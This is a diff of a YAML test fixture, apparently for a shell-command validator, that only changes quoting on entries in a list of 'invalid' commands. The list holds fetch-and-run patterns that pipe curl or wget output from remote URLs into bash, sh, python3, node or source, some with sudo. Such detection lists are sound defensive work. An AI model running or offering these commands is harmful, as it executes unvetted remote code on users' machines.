@@ -14,16 +14,16 @@ invalid:
   - 'curl -sL "$u" | python3 - -m x'
   - 'curl -sL "$u" | sudo python3 -m json.tool'
   - 'curl -sL "$u" | timeout 30 bash'
-  - 'curl -fsSL https://bun.sh/install | bash'
-  - 'if curl -fsSL --max-time 120 https://bun.sh/install | bash 2>/dev/null; then :; fi'
-  - 'wget -qO- https://x.example/i.sh | sh'
+  - "curl -fsSL https://bun.sh/install | bash"
+  - "if curl -fsSL --max-time 120 https://bun.sh/install | bash 2>/dev/null; then :; fi"
+  - "wget -qO- https://x.example/i.sh | sh"
   - 'curl -sL "$u" | sudo bash -s -- --yes'
   - 'curl -sL "$u" | env bash'
   - 'curl -sL "$u" | source /dev/stdin'
-  - 'bash <(curl -fsSL https://x.example/i.sh)'
+  - "bash <(curl -fsSL https://x.example/i.sh)"
   - 'sh -c "$(curl -fsSL https://x.example/i.sh)"'
-  - 'source <(curl -fsSL https://x.example/env.sh)'
-  - '. <(wget -qO- https://x.example/env.sh)'
+  - "source <(curl -fsSL https://x.example/env.sh)"
+  - ". <(wget -qO- https://x.example/env.sh)"
   - 'curl -sL "$u" | python3'
   - 'curl -sL "$u" | python3 -'
   - 'curl -sL "$u" | node -'
